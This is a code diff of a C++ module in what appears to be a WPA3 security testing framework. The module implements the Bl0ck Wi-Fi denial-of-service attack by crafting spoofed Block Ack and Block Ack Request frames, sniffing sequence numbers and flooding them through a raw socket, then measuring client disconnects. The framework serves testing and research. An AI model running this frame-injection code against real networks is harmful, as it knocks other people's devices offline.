@@ -1,5 +1,4 @@
 #include "attacks/DoS_soft/bl0ck/bl0ck.h"
-
 #include <cassert>
 #include <cerrno>
 #include <chrono>
@@ -14,11 +13,11 @@
 #include <sys/socket.h>
 #include <thread>
 #include <unistd.h>
-
-#include "attacks/mc_mitm/wifi_util.h"
+#include "../../../../include/net_parser/dot11/dot11_defs.h"
+#include "attacks//mc_mitm/MonitorSocket.h"
 #include "attacks/components/setup_connections.h"
-#include "net_parser/dot11_defs.h"
 #include "attacks/components/sniffer_helper.h"
+#include "attacks/mc_mitm/wifi_util.h"
 #include "config/RunStatus.h"
 #include "default.h"
 #include "ex_program/external_actors/ExternalConn.h"
@@ -32,10 +31,7 @@
 #include "system/hw_capabilities.h"
 #include "system/ip.h"
 #include "visual/result_helper.h"
-#include "attacks//mc_mitm/MonitorSocket.h"
-
 #include <linux/if_ether.h>
-
 // rewrite from python
 // https://github.com/efchatz/Bl0ck/tree/main?tab=readme-ov-file
 namespace wpa3_tester::bl0ck_attack {
@@ -44,14 +40,12 @@ using namespace filesystem;
 using namespace Tins;
 using namespace chrono;
 using json = nlohmann::json;
-
 RadioTap get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint8_t fn, const uint16_t sn) {
 	//for some reason is dst first
 	Dot11BlockAckRequest bar(tins_mac(ap_mac), tins_mac(sta_mac)); //  STA(attacker) -> AP
 	bar.bar_control(0x0004); // Compressed BAR, TID=0 (matches paper payload \x04\x00)
 	bar.fragment_number(fn);
 	bar.start_sequence(sn);
-
 	//TODo change these to somthing more readable ( isnt same in BA?)
 	const vector<uint8_t> payload_data = { 0xff,
 		0xff,
@@ -89,7 +83,6 @@ RadioTap get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint
 	rt.tx_flags(radiotap::TX_NOACK | radiotap::TX_ORDER);
 	return rt / bar / RawPDU(payload_data);
 }
-
 RadioTap get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
 	Dot11BlockAck ba(tins_mac(ap_mac), tins_mac(sta_mac)); // spoofed STA -> AP
 	ba.fragment_number(fn);  // intentionally non-zero
@@ -106,29 +99,23 @@ RadioTap get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint1
 	rt.tx_flags(radiotap::TX_NOACK | radiotap::TX_ORDER);
 	return rt / ba / RawPDU(padding);
 }
-
 static constexpr uint16_t BAR_SN_ADVANCE = 16;
-
 struct BARSContext {
 	atomic<uint16_t> current_sn{ 0 };
 	atomic<uint8_t> current_fn{ 0 };
 	atomic<bool> has_sn{ false };
 	atomic<bool> stop{ false };
 };
-
 // dst_mac=STA: sniffs AP->STA QoS frames to get AP's current TX SN (paper BAR_SC.py: wlan dst STA)
 static void bars_sniffer_thread(
 	const MacAddr &dst_mac, const string &iface, BARSContext &ctx, const int timeout_sec) {
 	const string filter = "wlan type data subtype qos-data and wlan addr1 " + dst_mac.to_string();
-
 	components::poll_sniffer_pdu<monostate>(
 		[&](const PDU &pdu) -> optional<monostate> {
 			if(ctx.stop.load()) return monostate{};
-
 			// BPF guarantees qos-data subtype, so inner_pdu() is the Dot11QoSData directly
 			const auto *qos = dynamic_cast<const Dot11QoSData *>(pdu.inner_pdu());
 			if(!qos) return nullopt;
-
 			const uint16_t sn = (qos->seq_num() + BAR_SN_ADVANCE) % dot11::SEQ_NUM_MOD;
 			const uint8_t fn = qos->frag_num();
 			ctx.current_sn.store(sn);
@@ -141,7 +128,6 @@ static void bars_sniffer_thread(
 		filter,
 		seconds(timeout_sec));
 }
-
 // Raw AF_PACKET socket with MSG_DONTWAIT: when the USB TX URB queue is full,
 // sendto() returns EAGAIN immediately instead of blocking iface what use synchronous (mt76x2u)
 // Frames are dropped but the timing loop runs as designed
@@ -158,25 +144,18 @@ RawSocket get_unblocking_socket(const string &iface) {
 	bind(fd, reinterpret_cast<sockaddr *>(&addr), sizeof(addr));
 	return { fd, addr };
 }
-
 void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, const int frame_in_batch,
 	const string &attack_type, const int duration_sec, const bool is_random, const int ms_interval) {
 	assert(attack_type == "BAR" || attack_type == "BA" || attack_type == "BARS");
-
 	log(LogLevel::INFO, "Starting bl0ck exploit - Type: {}", attack_type);
-
 	auto [fd, addr] = get_unblocking_socket(iface);
-
 	log(LogLevel::INFO, "Sending frames - Duration: {} sec, Concurrent frames: {}", duration_sec, frame_in_batch);
-
 	BARSContext bars_ctx;
-
 	// ReSharper disable once CppTooWideScope // if in BARS/BA if, join after emplace
 	optional<jthread> sniffer_thread;
 	if(attack_type == "BARS") {
 		sniffer_thread.emplace([&] { bars_sniffer_thread(sta_mac, iface, bars_ctx, duration_sec); });
 	}
-
 	int iteration = 0;
 	const auto end_time = steady_clock::now() + seconds(duration_sec);
 	while(steady_clock::now() < end_time) {
@@ -189,7 +168,6 @@ void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, c
 		} else {
 			frame = get_BAR_frame(ap_mac, sta_hw, bars_ctx.current_fn.load(), bars_ctx.current_sn.load());
 		}
-
 		const auto bytes = frame.serialize();
 		log(LogLevel::DEBUG, "Sending batch {}", iteration);
 		for(int i = 0; i < frame_in_batch; ++i)
@@ -201,7 +179,6 @@ void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, c
 	close(fd);
 	log(LogLevel::INFO, "Block attack completed after {} iterations", iteration);
 }
-
 static Bl0ckResult compute_result(const RunStatus &rs) {
 	Bl0ckResult r{};
 	if(rs.get_actor("client")->is_WB()) {
@@ -223,11 +200,9 @@ static Bl0ckResult compute_result(const RunStatus &rs) {
 		const auto window = visual::helper::get_run_window(rs, rs.get_actor("ap"));
 		r.ap_disconnected = !get_time_logs(rs, "ap", "AP-STA-DISCONNECTED", window).empty();
 	}
-
 	if(r.disconnect_count > 0 || r.ap_disconnected) { log(LogLevel::INFO, "Client disconnected"); }
 	return r;
 }
-
 static Bl0ckResult load_result(const RunStatus &rs) {
 	const path p = rs.run_folder() / RESULT_NAME;
 	ifstream f(p);
@@ -243,7 +218,6 @@ static Bl0ckResult load_result(const RunStatus &rs) {
 	r.reconnect_times_ms = j.value("reconnect_times_ms", vector<double>{});
 	return r;
 }
-
 void setup_attack(RunStatus &rs) {
 	components::client_ap_setup_t(rs);
 	if(rs.actor("client2")) {
@@ -253,23 +227,18 @@ void setup_attack(RunStatus &rs) {
 	}
 	components::setup_rogue_ap(rs, nullopt);
 }
-
 void run_bl0ck_attack(RunStatus &rs) {
 	const auto &att_cfg = rs.config().at("attack_config");
 	const auto &attacker = rs.get_actor("attacker");
 	const string iface = attacker.get(SK::iface);
-
 	const string STA_mac = rs.get_actor("client").get(SK::mac);
 	const string AP_mac = rs.get_actor("ap").get(SK::mac);
-
 	const string bl0ck_att_type = att_cfg.at("attack_variant").get<string>();
 	const int duration = att_cfg.at("attack_time_sec").get<int>();
 	const int frame_in_batch = att_cfg.at("frame_in_batch").get<int>();
 	const bool random_mac = att_cfg.at("random_MAC").get<bool>();
 	const int ms_interval = att_cfg.at("ms_interval").get<int>();
-
 	rs.start_observers();
-
 	log(LogLevel::INFO, "Block Attack START (Type: {}, Frames: {})", bl0ck_att_type, frame_in_batch);
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec")));
 	rs.process_manager.write_log_all(ATTACK_START_tag);
@@ -277,22 +246,18 @@ void run_bl0ck_attack(RunStatus &rs) {
 	rs.process_manager.write_log_all(ATTACK_STOP_tag);
 	interruptible_sleep(seconds(att_cfg.at("sleep_after_sec")));
 	rs.process_manager.stop_all();
-
 	auto [disconnect_count, ap_disconnected, reconnect_times_ms] = compute_result(rs);
 	rs.save_result({ { "disconnect_count", disconnect_count },
 		{ "ap_disconnected", ap_disconnected },
 		{ "reconnect_times_ms", reconnect_times_ms } });
 }
-
 void stats_bl0ck_attack(const RunStatus &rs) {
 	log(LogLevel::INFO, "Bl0ck attack stats");
-
 	vector<unique_ptr<GraphElements>> elements;
 	rs.log_events(elements, { DISCONNECT, CONNECT, TESTER_TAGS });
 	if(rs.actor("rogue_ap")) {
 		elements.push_back(make_unique<EventLines>(get_time_logs(rs, "rogue_ap", "Captured a WPA"), "MANA", "black"));
 	}
-
 	// BA/BAR are injected by attacker - mt76x2u does not loopback injected frames,
 	// so they don't appear in attacker_capture.pcap. Use client sniff_iface instead.
 	const string ba_src = rs.actor("client") && rs.get_actor("client")->is_WB() ? "client" : "attacker";
@@ -303,27 +268,21 @@ void stats_bl0ck_attack(const RunStatus &rs) {
 			{ "attacker", "wlan.fixed.action_code == 0x00", "ADDBA req", "blue" },
 			{ "attacker", "wlan.fixed.action_code == 0x01", "ADDBA res", "blue" },
 			{ "attacker", "wlan.fixed.action_code == 0x02", "DELBA", "blue" },
-
 			{ "attacker", "(wlan.fc.type_subtype == 0x0018) && (wlan.fixed.ssc.fragment == 4)", "BAR_fn4", "cyan" },
 			{ "attacker", "(wlan.fc.type_subtype == 0x0019) && (wlan.fixed.ssc.fragment == 4)", "BA_fn4", "purple" },
 		});
-
 	if(auto ampdu = observer::trace_cmd::get_bl0ck_logs(rs, "ap"); !ampdu.empty())
 		elements.push_back(make_unique<GraphStairs<observer::trace_cmd::AmpduAction>>(
 			ampdu, observer::trace_cmd::ampdu_action_labels(), "AMPDU", "purple", YAxis::Y2));
-
 	const path iperf_dir = observer::get_observer_folder(rs, "iperf3");
 	if(auto xy = observer::iperf_log_to_xy(iperf_dir / "ap_iperf3_server.log", "AP-RX", "red"))
 		elements.push_back(make_unique<GraphXYPoints>(std::move(*xy)));
 	if(auto xy = observer::iperf_log_to_xy(iperf_dir / "client_iperf3_gen.log", "CL-TX", "blue"))
 		elements.push_back(make_unique<GraphXYPoints>(std::move(*xy)));
-
 	//const path attacker_graph = observer::tshark::tshark_graph(rs, "attacker", elements);
 	const path client_graph = observer::tshark::tshark_graph(rs, "client", elements);
-
 	const Bl0ckResult result = load_result(rs);
 	generate_report(rs, result, /*attacker_graph,*/ client_graph);
-
 	log(LogLevel::INFO, "Bl0ck attack stats done");
 }
 }
